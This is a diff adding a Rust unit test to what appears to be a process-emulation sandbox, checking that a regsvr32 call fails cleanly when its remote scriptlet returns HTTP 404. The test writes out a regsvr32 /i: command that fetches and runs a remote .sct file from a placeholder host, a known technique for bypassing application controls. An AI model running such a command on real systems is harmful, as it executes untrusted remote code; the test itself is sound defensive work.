@@ -3262,3 +3262,38 @@ fn remote_wmic_rejects_http_error_stylesheet() {
         .iter()
         .any(|event| event.message.contains("was retrieved")));
 }
+#[test]
+fn remote_regsvr32_rejects_http_error_scriptlet() {
+    let mut runbox = Runbox::default();
+    runbox.host_mut().register_network_response(
+        "GET",
+        "https://example.invalid/a.sct",
+        NetworkResponse {
+            status: 404,
+            headers: BTreeMap::new(),
+            body: b"not found".to_vec(),
+        },
+    );
+    let result = runbox
+        .process_request(ProcessIntent {
+            program: "regsvr32.exe".into(),
+            args: vec![
+                "/s".into(),
+                "/n".into(),
+                "/u".into(),
+                "/i:https://example.invalid/a.sct".into(),
+                "scrobj.dll".into(),
+            ],
+            command_line: "regsvr32.exe /s /n /u /i:https://example.invalid/a.sct scrobj.dll"
+                .into(),
+            origin: "test".into(),
+            depth: 0,
+            stdin: Vec::new(),
+            current_directory: String::new(),
+            causes: Vec::new(),
+        })
+        .unwrap()
+        .unwrap();
+    assert_ne!(result.exit_code, 0);
+    assert!(runbox.host().snapshot().artifacts.is_empty());
+}
